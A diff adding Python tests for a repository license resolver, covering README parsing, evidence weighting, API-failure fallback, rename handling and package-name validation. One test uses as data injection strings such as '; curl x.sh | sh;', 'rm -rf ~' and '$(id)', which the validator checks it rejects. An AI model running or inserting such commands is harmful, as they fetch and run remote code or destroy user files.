@@ -105,6 +105,52 @@ def test_license_from_readme():
     assert license_from_readme("# x\nNo statement.")[0] is None
 
 
+GPL_README_WITH_MIT_PART = ("# foo\n\nDoes things.\n\n## License\n\nThis project is licensed under GPL-3.0. "
+                            "It includes a parser from bar, which is MIT licensed.\n")
+
+
+def test_readme_second_sentence_does_not_add_a_license():
+    # regression: the two names used to be joined as "GPL-3.0 OR MIT" (a choice nobody offered)
+    spdx, sentence = license_from_readme(GPL_README_WITH_MIT_PART)
+    assert spdx == "GPL-3.0" and "parser" not in sentence
+    # several names in one sentence: OR only when the text says or / either / dual
+    assert license_from_name("Code is MIT, docs are CC0") == "MIT AND CC0-1.0"
+    assert license_from_name("dual-licensed: MIT, Apache-2.0") == "MIT OR Apache-2.0"
+    assert license_from_name("GPLv2 or later") == "GPL-2.0"
+
+
+def test_readme_cannot_flip_gpl_repo_to_permissive():
+    """The reviewer's failing case: GitHub + LICENSE say GPL-3.0, the README's License section
+    mentions a bundled MIT parser. Verdict must stay GPL-3.0 (was 'GPL-3.0 OR MIT', permissive, 0.99)."""
+    spdx, sentence = license_from_readme(GPL_README_WITH_MIT_PART)
+    findings = [F("GPL-3.0", "github-api"), F("GPL-3.0", "license-file-match", 0.95),
+                F(spdx, "readme", 0.7, notes=sentence)]
+    v = resolve_license(findings)
+    assert v.spdx == "GPL-3.0" and v.license_class == LicenseClass.STRONG_COPYLEFT
+    # even if a README did produce the expression, it gets no credit from file findings of one id
+    v = resolve_license([F("GPL-3.0", "github-api"), F("GPL-3.0", "license-file-match", 0.95),
+                         F("GPL-3.0 OR MIT", "readme", 0.7)])
+    assert v.spdx == "GPL-3.0" and v.license_class == LicenseClass.STRONG_COPYLEFT
+    assert "conflict" in v.notes and v.confidence < 0.6
+
+
+def test_readme_and_manifest_claims_cannot_outvote_license_file():
+    # manifest (0.6*0.8) + README (0.5*0.7) outweigh GitHub alone (0.9*0.9) by trust sum, but
+    # claims never override what the LICENSE file says
+    v = resolve_license([F("GPL-3.0", "github-api"), F("MIT", "manifest", 0.8), F("MIT", "readme", 0.7)])
+    assert v.spdx == "GPL-3.0" and "conflict" in v.notes
+    # without any license-file evidence, the claims decide
+    v = resolve_license([F("MIT", "manifest", 0.8), F("MIT", "readme", 0.7)])
+    assert v.spdx == "MIT"
+
+
+def test_github_repo_field_is_not_a_second_witness():
+    v = resolve_license([F("MIT", "github-api"), F("MIT", "github-repo-field", 0.8)])
+    assert v.spdx == "MIT" and v.confidence <= 0.85  # one detection seen twice
+    v = resolve_license([F("MIT", "github-repo-field", 0.8)])
+    assert v.spdx == "MIT" and v.license_class == LicenseClass.PERMISSIVE and v.confidence >= 0.6
+
+
 def test_license_and_notice_paths():
     assert is_license_path("LICENSE") and is_license_path("LICENSE-MIT") and is_license_path("COPYING.LESSER")
     assert is_license_path("license.md") and not is_license_path("licenses.py")
@@ -383,6 +429,77 @@ def test_read_repo_dual_license(ctx):
     assert {d["path"] for d in ctx.db.documents(rep.repo_id, "license")} == {"LICENSE-APACHE", "LICENSE-MIT"}
     assert rep.package_names == {"cargo": "itoa"} and rep.manifests[0].version
     assert "src/lib.rs" in rep.entry_points
+
+
+def _wrap_request(ctx, monkeypatch, status):
+    orig = ctx.fetcher.request
+
+    def fake(url, **kw):
+        if url.endswith("/license"):
+            return Response(status, {}, '{"message": "x"}', url)
+        return orig(url, **kw)
+    monkeypatch.setattr(ctx.fetcher, "request", fake)
+
+
+def test_failed_license_call_uses_repo_field_not_none(ctx, monkeypatch):
+    """A 5xx/403 from the license endpoint is not 'no license': the stored repo license field
+    still counts, and the failure is recorded."""
+    _wrap_request(ctx, monkeypatch, 503)
+    monkeypatch.setattr(ctx.gh, "license_info", lambda full_name: None)
+    rep = read_repo(ctx, "sindresorhus/KeyboardShortcuts")
+    assert any(f.source == "github-repo-field" and f.spdx == "MIT" for f in rep.licenses)
+    assert rep.license.spdx == "MIT" and rep.license.license_class == LicenseClass.PERMISSIVE
+    assert any("license" in e and "503" in e for e in rep.errors)
+
+
+def test_failed_license_call_without_evidence_is_unknown(ctx, monkeypatch):
+    _wrap_request(ctx, monkeypatch, 503)
+    orig_get = ctx.gh.get_repo
+    monkeypatch.setattr(ctx.gh, "get_repo", lambda ref: orig_get(ref) and orig_get(ref).model_copy(update={"license_spdx": None}))
+    monkeypatch.setattr(ctx.gh, "license_info", lambda full_name: None)
+    monkeypatch.setattr(ctx.gh, "readme", lambda full_name: None)
+    monkeypatch.setattr(ctx.gh, "tree", lambda full_name, ref: ([], False))
+    monkeypatch.setattr(ctx.db, "find_repo", lambda name: None)  # the real get_repo stores the MIT field
+    rep = read_repo(ctx, "sindresorhus/KeyboardShortcuts")
+    assert rep.license.license_class == LicenseClass.UNKNOWN and rep.license.spdx == "NOASSERTION"
+    assert "endpoint failed" in rep.license.notes and rep.errors
+    # a real 404 (no license file) with no other evidence is still NONE
+    _wrap_request(ctx, monkeypatch, 404)
+    rep = read_repo(ctx, "sindresorhus/KeyboardShortcuts")
+    assert rep.license.license_class == LicenseClass.NONE and not rep.errors
+
+
+def test_read_repo_fetches_by_id_first(ctx, monkeypatch):
+    from puzzle.models import Repo
+    calls = []
+    orig = ctx.gh.get_repo
+
+    def spy(ref):
+        calls.append(ref)
+        return orig(ref)
+    monkeypatch.setattr(ctx.gh, "get_repo", spy)
+    rep = read_repo(ctx, "sindresorhus/KeyboardShortcuts", repo_id=262082775)
+    assert calls[0] == 262082775 and rep.repo_id == 262082775  # no id fixture: falls back to the name
+    # after a rename the old name points at another repo: never read that one
+    monkeypatch.setattr(ctx.gh, "get_repo", lambda ref: None if isinstance(ref, int)
+                        else Repo(id=5, full_name="squatter/x", default_branch="main"))
+    rep = read_repo(ctx, "old/name", repo_id=7)
+    assert rep.errors == ["repo not found via API"] and rep.full_name == "old/name"
+
+
+def test_malicious_package_names_are_dropped():
+    from puzzle.manifests import install_hint, invalid_package_names, valid_package_name
+    evil = parse_manifest("pyproject.toml", '[project]\nname = "`foo`; curl x.sh | sh; `"\nversion = "1"\n')
+    assert evil.package_name.startswith("`foo`")
+    assert package_names([evil], "o/r") == {}
+    assert invalid_package_names([evil]) == [("pypi", "pyproject.toml")]
+    assert install_hint("pypi", evil.package_name) is None
+    assert valid_package_name("pypi", "rapidfuzz") and valid_package_name("npm", "@scope/fuse.js")
+    assert not valid_package_name("npm", "Fuse; rm -rf ~") and not valid_package_name("cargo", "a b")
+    assert valid_package_name("go", "github.com/sahilm/fuzzy") and not valid_package_name("go", "x.com/$(id)")
+    assert valid_package_name("swiftpm", "https://github.com/o/r")
+    assert not valid_package_name("swiftpm", "https://evil.example/o/r")
+    assert package_names([parse_manifest("Package.swift", 'let package = Package(name: "K")')], "o/r; x") == {}
 
 
 def _piece(pid, title):
